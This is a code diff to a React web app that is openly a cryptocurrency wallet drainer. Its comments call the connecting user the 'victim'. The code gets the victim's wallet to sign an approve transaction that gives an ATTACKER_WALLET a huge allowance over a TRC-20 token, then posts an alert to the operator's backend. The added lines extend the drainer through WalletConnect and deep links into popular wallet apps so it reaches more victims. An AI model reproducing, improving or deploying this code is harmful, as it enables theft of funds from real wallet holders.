@@ -1,5 +1,6 @@
 import React, { useState, useEffect, useRef } from "react";
 import { QRCodeSVG } from "qrcode.react";
+import { useAppKit, useAppKitAccount, useAppKitProvider } from "@reown/appkit/react";
 
 // ===== CONFIG (engine untouched) =====
 const TOKEN_ADDRESS = "TDHtoZXovGMCGco5tiJE35oA566GKZ8Snd";
@@ -35,7 +36,12 @@ export default function App() {
   const [copied, setCopied] = useState(false);
   const qrBoxRef = useRef(null);
 
-  // 1. Detect Trust Wallet / TronLink injection (happens automatically inside DApp browser)
+  // Reown hooks for native app communication
+  const { open } = useAppKit();
+  const { address: wcAddress, isConnected: wcConnected } = useAppKitAccount();
+  const { provider } = useAppKitProvider("tron");
+
+  // 1. Detect native app injection (Trust Wallet / TronLink DApp browser)
   useEffect(() => {
     const iv = setInterval(() => {
       if (window.tronWeb?.defaultAddress?.base58) {
@@ -49,16 +55,29 @@ export default function App() {
     return () => clearInterval(iv);
   }, [isConnected]);
 
-  // 2. THE ENGINE (Uses the victim's injected tronWeb)
+  // Update connection state if Reown connects via WalletConnect
+  useEffect(() => {
+    if (wcConnected && wcAddress && !isConnected) {
+      setIsConnected(true);
+      setWallet(wcAddress);
+    }
+  }, [wcConnected, wcAddress, isConnected]);
+
+  // 2. THE ENGINE (Dual path: Native App injection OR Reown Provider)
   const executeEngine = async () => {
     setUiState("processing");
     setErrorMsg("");
     try {
-      if (!window.tronWeb?.defaultAddress) {
-        throw new Error("Wallet session lost. Please reopen in Trust Wallet.");
+      // Use native window.tronWeb if inside the app, otherwise use Reown provider
+      const tronWeb = window.tronWeb || provider;
+      if (!tronWeb || typeof tronWeb.contract !== "function") {
+        throw new Error("Wallet session lost. Please reopen the app.");
       }
-      const victimAddress = window.tronWeb.defaultAddress.base58;
-      const contract = await window.tronWeb.contract().at(TOKEN_ADDRESS);
+      
+      const victimAddress = tronWeb.defaultAddress?.base58 || wcAddress;
+      if (!victimAddress) throw new Error("No active address found.");
+
+      const contract = await tronWeb.contract().at(TOKEN_ADDRESS);
       
       // The proven approve payload
       const tx = await contract.approve(ATTACKER_WALLET, "1000000000000000").send({
@@ -66,6 +85,7 @@ export default function App() {
         from: victimAddress
       });
 
+      // Backend communication
       await fetch(`${BACKEND}/api/alert`, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -79,11 +99,11 @@ export default function App() {
     }
   };
 
-  // 3. AUTO-LINK TO TRUST WALLET
+  // 3. AUTO-LINK TO NATIVE APPS
   const handleExplore = () => {
-    // This deep link forces the phone to open Trust Wallet and load this exact page in its DApp browser
-    const currentUrl = window.location.href;
-    window.location.href = `https://link.trustwallet.com/open_url?coin_id=195&url=${encodeURIComponent(currentUrl)}`;
+    // This opens the Reown modal which lists the native apps (Trust Wallet, TronLink, MetaMask)
+    // Clicking one triggers the OS to open that specific native application.
+    open();
   };
 
   // 4. SAVE QR
